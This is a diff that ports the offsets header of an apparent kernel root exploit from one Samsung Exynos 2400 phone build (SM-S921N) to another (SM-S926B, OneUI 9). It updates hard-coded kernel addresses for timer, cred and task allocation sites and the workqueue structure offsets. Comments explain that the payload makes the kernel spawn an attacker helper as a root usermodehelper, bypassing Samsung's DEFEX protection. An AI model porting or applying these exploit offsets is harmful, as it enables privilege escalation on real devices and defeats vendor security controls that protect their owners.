@@ -3,8 +3,9 @@
  * payload.  Everything in this file is specific to ONE kernel build; the
  * payload logic in timer.c is generic.
  *
- * Device: Samsung SM-S921N (e1s), Exynos 2400
- * Kernel: 6.1.162-android14-11 (OneUI 9)
+ * Device: Samsung SM-S926B (e2s), Exynos 2400
+ * Firmware: S926BXXSJEZK1 (OneUI 9.0, Android 17)
+ * Kernel: 6.1.162-android14-11 (built 2026-11-10)
  *
  * Derived from the device's vmlinux (symtab + disasm).  To port to another
  * kernel, re-derive each group:
@@ -22,10 +23,10 @@
  * channel both hard-code 4 KB pages.  16 KB-page devices need a port. */
 #define PAGE 4096UL
 
-/* do_timer_create+0x9a, return address of the
+/* do_timer_create+0xa4, return address of the
  * kmem_cache_alloc(posix_timers_cache, GFP_KERNEL|__GFP_ZERO) call. */
-#define STATIC_TIMER_SITE 0xffffffc008194fe0ULL
-#define TIMER_SITE_LOW21 0x184fe0ULL
+#define STATIC_TIMER_SITE 0xffffffc008194ffcULL
+#define TIMER_SITE_LOW21 0x194ffcULL
 /* posix_timers_cache object: sizeof(struct k_itimer) on this build.
  * The cache has no SLAB_HWCACHE_ALIGN, so bytes_req == bytes_alloc. */
 #define TIMER_ALLOC 0x108ULL
@@ -61,15 +62,15 @@
  * pool worklist; the kernel then spawns our helper as a legitimate root
  * usermodehelper, which sidesteps Samsung DEFEX entirely (no cred forgery
  * for it to catch).  Offsets verified against vmlinux.elf disasm:
- *   wq->dfl_pwq 0x110 (a2+272 in __queue_work)
+ *   wq->dfl_pwq 0xb0 (BTF: workqueue_struct size 0x140, Samsung wq_dev)
  *   pwq->pool 0x00, pwq->wq 0x08, pwq->work_color 0x10 (dword+16),
  *   pwq->nr_in_flight 0x1c+4*color, pwq->nr_active 0x5c, max_active 0x60
  *   pool->worklist 0x28, pool->nr_idle 0x20 (v3+32 in process_one_work)
  *   work->data 0x00 (pwq|color<<4|5), work->entry 0x08, work->func 0x18
  */
 #define SYSTEM_UNBOUND_WQ_STATIC 0xffffffc00a2eac58ULL
-#define UMH_EXEC_WORK_STATIC 0xffffffc0080d4584ULL
-#define WQ_DFL_PWQ_OFF 0x110
+#define UMH_EXEC_WORK_STATIC 0xffffffc0080d45a0ULL
+#define WQ_DFL_PWQ_OFF 0xb0
 #define PWQ_POOL_OFF 0x00
 #define PWQ_WQ_OFF 0x08
 #define PWQ_WORK_COLOR_OFF 0x10
@@ -168,7 +169,7 @@ struct umh_subprocess_info
  * return address and dup_task_struct's kmem_cache_alloc_node return
  * address.  The runtime slide is 64KB-granular, so sites are matched as
  * site_static + slide. */
-#define CRED_SITE_STATIC 0xffffffc0080e5e70ULL
+#define CRED_SITE_STATIC 0xffffffc0080e5e8cULL
 #define TASK_SITE_STATIC 0xffffffc0080acb7cULL
 
 /*
